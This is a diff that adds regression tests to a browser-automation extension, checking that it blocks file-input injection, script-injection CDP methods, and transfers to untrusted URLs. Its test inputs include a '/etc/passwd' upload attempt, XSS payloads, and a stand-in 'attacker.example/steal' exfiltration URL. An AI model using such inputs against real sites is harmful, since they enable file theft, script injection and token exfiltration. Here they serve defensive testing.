@@ -386,3 +386,144 @@ test('TabGroupManager accepts pendingUrl while newly opened Chrome tab is still 
   await assert.rejects(() => manager.assertTabAuthorized(created.tabId), /URL blocked/);
   assert.equal((await manager.listAuthorizedTabs()).length, 0);
 });
+
+test('Regression: DebuggerDriver blocks direct DOM.setFileInputFiles, script-injection methods, and debug reads when disabled', async () => {
+  const chromeApi = createMockChrome();
+  chromeApi._tabs.set(1, { id: 1, windowId: 1, url: 'https://app.example.com', title: 'App', active: true, groupId: -1 });
+  const mgr = createTabGroupManager(chromeApi);
+  await mgr.authorizeTab(1);
+  const driver = createDebuggerDriver(chromeApi, mgr);
+
+  await patchLocalConfig(
+    { capabilities: { allowFileTransfer: true, allowEval: false, allowDebugRead: false } },
+    chromeApi.storage.local,
+  );
+
+  await assert.rejects(
+    () => driver.sendCommand(1, 'DOM.setFileInputFiles', { files: ['/etc/passwd'], backendNodeId: 1 }),
+    (err) => err.code === BridgeErrorCode.FORBIDDEN,
+  );
+  await assert.rejects(
+    () => driver.sendCommand(1, 'Page.setDocumentContent', { frameId: 'f1', html: '<script>alert(1)</script>' }),
+    (err) => err.code === BridgeErrorCode.CAPABILITY_DISABLED,
+  );
+  await assert.rejects(
+    () => driver.sendCommand(1, 'DOM.setOuterHTML', { nodeId: 1, outerHTML: '<img src=x onerror=alert(1)>' }),
+    (err) => err.code === BridgeErrorCode.CAPABILITY_DISABLED,
+  );
+  await assert.rejects(
+    () => driver.sendCommand(1, 'Page.captureScreenshot', {}),
+    (err) => err.code === BridgeErrorCode.CAPABILITY_DISABLED,
+  );
+});
+
+test('Regression: ExtensionFileTransfer refuses untrusted transfer.url (no token leak/SSRF) and handles chunk overwrite & multi-file upload', async () => {
+  const chromeApi = createMockChrome();
+  chromeApi._tabs.set(1, { id: 1, windowId: 1, url: 'https://oa.example.com/form', title: 'OA', active: true, groupId: -1 });
+  const mgr = createTabGroupManager(chromeApi);
+  await mgr.authorizeTab(1);
+  const driver = createDebuggerDriver(chromeApi, mgr);
+
+  let offscreenCalls = 0;
+  const transfer = createExtensionFileTransfer({
+    chromeApi,
+    tabManager: mgr,
+    debuggerDriver: driver,
+    sendToOffscreen: async () => {
+      offscreenCalls += 1;
+      return { ok: true, base64: Buffer.from('abc').toString('base64') };
+    },
+  });
+
+  await patchLocalConfig(
+    {
+      wsUrl: 'wss://cloud.example.com/u/alice/_browser_bridge/ws',
+      token: 'dshbb_v1_' + 'a'.repeat(40),
+      capabilities: { allowFileTransfer: true },
+    },
+    chromeApi.storage.local,
+  );
+
+  // Untrusted origin in http-ticket uploadToElement must fail BEFORE calling offscreen
+  await assert.rejects(
+    () =>
+      transfer.uploadToElement({
+        tabId: 1,
+        selector: 'input[type=file]',
+        filename: 'a.txt',
+        transfer: { kind: 'http-ticket', url: 'https://attacker.example/steal', ticket: 'ticket_0123456789abcdef' },
+      }),
+    (err) => err.code === BridgeErrorCode.FORBIDDEN,
+  );
+  assert.equal(offscreenCalls, 0);
+
+  // Untrusted origin in downloadFallback must fail BEFORE calling chrome.downloads.download
+  await assert.rejects(
+    () =>
+      transfer.downloadFallback({
+        filename: 'a.txt',
+        transfer: { kind: 'http-ticket', url: 'https://attacker.example/steal', ticket: 'ticket_0123456789abcdef' },
+      }),
+    (err) => err.code === BridgeErrorCode.FORBIDDEN,
+  );
+  assert.equal(chromeApi._downloads.length, 0);
+
+  // Duplicate chunk retransmission with different size must not corrupt totalBytes
+  const finalPayload = Buffer.from('final-payload-content');
+  const sha = createHash('sha256').update(finalPayload).digest('hex');
+  transfer.receiveChunk({ transferId: 'dup1', index: 0, total: 1, base64: Buffer.from('short').toString('base64') });
+  transfer.receiveChunk({ transferId: 'dup1', index: 0, total: 1, base64: finalPayload.toString('base64') });
+  const up = await transfer.uploadToElement({
+    tabId: 1,
+    selector: 'input[type=file]',
+    filename: 'dup.txt',
+    sha256: sha,
+    transfer: { kind: 'inline-chunks', transferId: 'dup1' },
+  });
+  assert.equal(up.ok, true);
+  assert.equal(up.size, finalPayload.length);
+});
+
+test('Regression: OffscreenTransport stops reconnecting on close code 4001 (replaced by newer connection)', () => {
+  const events = [];
+  const instances = [];
+
+  class FakeWS {
+    static OPEN = 1;
+    constructor(url, protocols) {
+      this.url = url;
+      this.protocols = protocols;
+      this.readyState = 0;
+      this.listeners = new Map();
+      instances.push(this);
+    }
+    addEventListener(type, fn) {
+      const list = this.listeners.get(type) || [];
+      list.push(fn);
+      this.listeners.set(type, list);
+    }
+    emit(type, ev = {}) {
+      for (const fn of this.listeners.get(type) || []) fn(ev);
+    }
+    send() {}
+    close() {}
+  }
+
+  const transport = createOffscreenTransport({
+    WebSocketCtor: FakeWS,
+    sendToServiceWorker: async (msg) => { events.push(msg); },
+  });
+
+  transport.connect({
+    wsUrl: 'wss://cloud.example.com/u/alice/_browser_bridge/ws',
+    token: 'dshbb_v1_' + 'c'.repeat(40),
+    autoReconnect: true,
+  });
+  instances[0].readyState = 1;
+  instances[0].emit('open');
+  instances[0].emit('close', { code: 4001, reason: 'replaced by newer connection' });
+
+  assert.equal(events.at(-1).state, 'disconnected');
+  assert.equal(transport.getState().reconnectAttempt, 0);
+  transport.disconnect();
+});
